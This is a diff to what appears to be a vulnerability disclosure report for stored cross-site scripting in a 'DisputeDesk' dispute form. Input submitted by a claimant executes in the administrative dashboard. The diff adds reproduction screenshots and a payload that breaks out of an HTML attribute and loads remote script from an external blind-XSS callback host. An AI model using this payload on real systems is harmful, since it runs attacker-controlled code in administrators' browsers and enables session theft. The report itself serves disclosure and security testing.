@@ -17,28 +17,34 @@ The supplied test description reports an external XSS callback associated with t
 5. Locate the submitted dispute in the administrative dashboard.
 6. Check how the stored input is rendered and verify whether JavaScript execution occurs in the authorized test environment.
 
-## POC (Proof of Concept)
-
 **Payload Used:**
 
-<!-- Insert independently verified test payload here. -->
+```html
+'"><script src=https://xss.report/c/yash0801></script>
+```
 
-**Screenshot 1: Test input supplied in claimant and transaction details.**
+## POC (Proof of Concept)
 
+**Screenshot 1: Payload input in form.**
 
-**Screenshot 2: Test values entered in dispute narrative and resolution fields.**
-
+<img width="958" height="505" alt="image" src="https://github.com/user-attachments/assets/bee8fa2d-6bc6-447e-954f-04a46e61b504" />
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/a9150838-36b7-4cb0-a916-46a4a1403dfe" />
 
 **Screenshot 3: Successful dispute registration with the assigned case reference.**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/746fed27-4eb1-4a7e-803b-ad78e33bbcbc" />
 
 **Screenshot 4: DisputeDesk administrative authentication page.**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/3c70b373-a8f8-493d-9845-4bc04a0266f2" />
 
 **Screenshot 5: Stored claimant information displayed in the administrative dashboard.**
 
+<img width="959" height="506" alt="image" src="https://github.com/user-attachments/assets/c31a5449-2c3d-459b-8aaf-422a34db1009" />
 
 **Screenshot 6: Proof-of-execution activity recorded during authorized testing.**
+
+<img width="959" height="506" alt="image" src="https://github.com/user-attachments/assets/41989942-8175-42d2-ae8c-cfb06148ca24" />
 
 
 **Screenshot 7: Additional execution evidence associated with the reviewed case.**
